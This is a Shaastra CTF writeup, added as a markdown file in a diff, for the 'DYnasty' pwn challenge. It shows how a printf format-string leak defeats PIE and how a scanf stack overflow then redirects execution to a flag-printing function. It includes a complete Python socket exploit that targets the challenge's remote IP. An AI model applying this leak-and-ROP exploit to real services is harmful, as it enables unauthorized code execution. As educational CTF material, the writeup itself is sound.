@@ -1,0 +1,440 @@
+# DYnasty – Shaastra CTF Writeup
+
+**Category:** Pwn  
+**Challenge:** DYnasty  
+**Flag:** `Shaastra{th3_n0rth_r3m3mb3rs_3v3ry_r3turn_4ddr3ss}`
+
+## 1. Challenge Description
+
+The challenge provides an ELF binary named `DYnasty`.
+
+The program asks for two inputs:
+- First, it asks for a username and echoes it back.
+- Then, it asks for another word.
+
+The objective is to analyze the binary and exploit the vulnerabilities to retrieve the flag from the remote service.
+
+Remote connection:
+
+```bash
+nc 34.100.195.217 5000
+```
+
+## 2. Initial Binary Analysis
+
+First, identify the binary type:
+
+```bash
+file DYnasty
+```
+
+Output:
+
+```text
+ELF 64-bit LSB pie executable, x86-64
+```
+
+This tells us that the binary is:
+- 64-bit ELF.
+- Dynamically linked.
+- Position Independent Executable (PIE).
+
+Next, inspect the available strings:
+
+```bash
+strings -a DYnasty
+```
+
+Interesting output:
+
+```text
+cat D_A_flag.txt
+Enter input:
+Enter input again:
+```
+
+The most interesting string is:
+
+```text
+cat D_A_flag.txt
+```
+
+This suggests that the binary contains a function that executes a command to display the flag file.
+
+## 3. Identify Interesting Functions
+
+Use `nm` to list the binary's symbols:
+
+```bash
+nm -C DYnasty
+```
+
+An interesting function appears:
+
+```text
+pf()
+```
+
+This is worth investigating because it may be the hidden function responsible for retrieving the flag.
+
+Disassemble the binary:
+
+```bash
+objdump -d -Mintel DYnasty
+```
+
+Locate the `pf()` function.
+
+Its assembly shows:
+
+```asm
+1169:
+    push rbp
+    mov rbp,rsp
+    lea rax,[rip+0xe90]
+    mov rdi,rax
+    call system@plt
+```
+
+The function calls:
+
+```c
+system("cat D_A_flag.txt");
+```
+
+Therefore, `pf()` is our target function.
+
+Its original offset in the PIE binary is:
+
+```text
+pf() = 0x1169
+```
+
+However, because PIE is enabled, its actual runtime address changes each time the program runs.
+
+We need to find a way to calculate that address dynamically.
+
+## 4. Discover the Format String Vulnerability
+
+Now inspect the `vuln()` function:
+
+```bash
+objdump -d -Mintel DYnasty
+```
+
+The important instructions are:
+
+```asm
+lea rax,[rbp-0x40]
+lea rdx,[rip+...]
+mov rsi,rax
+mov rdi,rdx
+call __isoc23_scanf@plt
+```
+
+This reads the first input into a stack buffer.
+
+After that, the program executes:
+
+```asm
+lea rax,[rbp-0x40]
+mov rdi,rax
+call printf@plt
+```
+
+This is the vulnerability.
+
+Instead of using:
+
+```c
+printf("%s", buffer);
+```
+
+the program directly uses:
+
+```c
+printf(buffer);
+```
+
+Therefore, user input is treated as a format string.
+
+We can exploit this using format specifiers such as:
+
+```text
+%p
+%p
+%p
+```
+
+These cause `printf()` to display values from the stack and registers.
+
+This can expose memory addresses.
+
+## 5. Leak the PIE Address
+
+Since PIE is enabled, we need to obtain the program's runtime base address.
+
+I used the following input:
+
+```text
+%15$p
+```
+
+The format specifier `%15$p` prints the 15th argument interpreted as a pointer.
+
+For this binary, it reveals the return address in `main()`.
+
+The relevant assembly in `main()` is:
+
+```asm
+0000000000001203 <main>:
+    push rbp
+    mov rbp,rsp
+    call 117f <vuln>
+    mov eax,0x0
+```
+
+The instruction immediately after the call is at:
+
+```text
+0x120c
+```
+
+Therefore:
+
+```text
+Leaked address = PIE base + 0x120c
+```
+
+We can calculate the PIE base:
+
+```text
+PIE base = leaked address - 0x120c
+```
+
+This allows us to calculate the actual address of `pf()`:
+
+```text
+pf address = PIE base + 0x1169
+```
+
+Now we know where the hidden function is located at runtime.
+
+## 6. Discover the Buffer Overflow
+
+The program also asks for a second input.
+
+Looking at the assembly again, we find another call to:
+
+```asm
+call __isoc23_scanf@plt
+```
+
+It uses the same stack buffer and the same `%s` format.
+
+The buffer is allocated using:
+
+```asm
+sub rsp,0x40
+```
+
+This means the buffer size is:
+
+```text
+0x40 = 64 bytes
+```
+
+However, `%s` has no maximum input length specified.
+
+Therefore, a long second input can overflow the buffer and overwrite the saved return address.
+
+### Calculate the return address offset
+
+The stack layout is:
+
+| Stack element | Offset from buffer |
+|---|---:|
+| Buffer | 0 |
+| Saved RBP | 64 bytes |
+| Saved RIP | 72 bytes |
+
+Calculation:
+
+```text
+Buffer size       = 0x40 = 64
+Saved RBP         = 8 bytes
+Return address    = 64 + 8
+                  = 72 bytes
+```
+
+Therefore, we need 72 padding bytes before writing our target addresses.
+
+## 7. Find a RET Gadget for Stack Alignment
+
+There is one more important detail.
+
+When redirecting execution directly to `pf()`, the stack alignment can be incorrect for the subsequent `system()` call.
+
+To fix this, we can use a single `ret` instruction before calling `pf()`.
+
+The binary contains a `ret` instruction at:
+
+```text
+0x101a
+```
+
+Because PIE is enabled, its runtime address is:
+
+```text
+RET address = PIE base + 0x101a
+```
+
+Our final ROP chain will be:
+
+```text
+72 bytes padding
++
+RET gadget address
++
+pf() address
+```
+
+The extra `ret` aligns the stack correctly before entering `pf()`.
+
+## 8. Build the Exploit
+
+We can automate the entire process using Python and sockets.
+
+Create a file named:
+
+```text
+exploit.py
+```
+
+Install pwntools if you want to use its helper functions for packing addresses:
+
+```bash
+pip install pwntools
+```
+
+### Complete exploit
+
+```python
+import socket
+import struct
+import re
+
+HOST = "34.100.195.217"
+PORT = 5000
+
+def recv_until(sock, marker):
+    data = b""
+
+    while marker not in data:
+        chunk = sock.recv(4096)
+
+        if not chunk:
+            raise ConnectionError("Connection closed")
+
+        data += chunk
+
+    return data
+
+
+# Connect to the server
+s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+s.connect((HOST, PORT))
+
+# Receive first prompt
+print(recv_until(s, b"Enter input: ").decode(errors="replace"))
+
+# Step 1: Leak PIE address
+s.sendall(b"%15$p\n")
+
+response = recv_until(s, b"Enter input again: ")
+
+print(response.decode(errors="replace"))
+
+# Extract leaked address
+match = re.search(rb"0x[0-9a-fA-F]+", response)
+
+if not match:
+    raise ValueError("Could not find leaked address")
+
+leak = int(match.group(0), 16)
+
+print("[+] Leaked address:", hex(leak))
+
+# Step 2: Calculate PIE base
+pie_base = leak - 0x120c
+
+print("[+] PIE base:", hex(pie_base))
+
+# Step 3: Calculate function and gadget addresses
+ret = pie_base + 0x101a
+win = pie_base + 0x1169
+
+print("[+] RET gadget:", hex(ret))
+print("[+] pf() address:", hex(win))
+
+# Step 4: Build ROP payload
+payload = b"A" * 72
+payload += struct.pack("<Q", ret)
+payload += struct.pack("<Q", win)
+payload += b"\n"
+
+# Step 5: Send second input
+s.sendall(payload)
+
+# Step 6: Receive flag
+while True:
+    try:
+        data = s.recv(4096)
+
+        if not data:
+            break
+
+        print(data.decode(errors="replace"), end="")
+
+    except ConnectionError:
+        break
+
+s.close()
+```
+
+Run the exploit:
+
+```bash
+python3 exploit.py
+```
+
+### What happens?
+
+The exploit performs the following operations:
+
+1. Connects to the remote server.
+2. Sends `%15$p` to trigger the format string vulnerability.
+3. Extracts the leaked return address.
+4. Calculates the PIE base address.
+5. Calculates the runtime address of `pf()`.
+6. Builds a payload containing 72 padding bytes, a `ret` gadget, and the `pf()` address.
+7. Sends the payload as the second input.
+8. Redirects execution to `pf()`.
+9. Executes `cat D_A_flag.txt` and retrieves the flag.
+
+## 9. Final Flag
+
+```text
+Shaastra{th3_n0rth_r3m3mb3rs_3v3ry_r3turn_4ddr3ss}
+```
+
+## 10. Conclusion
+
+This challenge combines two common binary exploitation vulnerabilities.
+
+The first vulnerability is a **format string vulnerability** caused by passing user-controlled input directly to `printf()`. It allows us to leak a return address and calculate the PIE base.
+
+The second vulnerability is a **stack-based buffer overflow** caused by using `scanf("%s", buffer)` without limiting the input length.
+
+By combining both vulnerabilities, we can bypass PIE address randomization and overwrite the saved return address to execute the hidden `pf()` function.
+
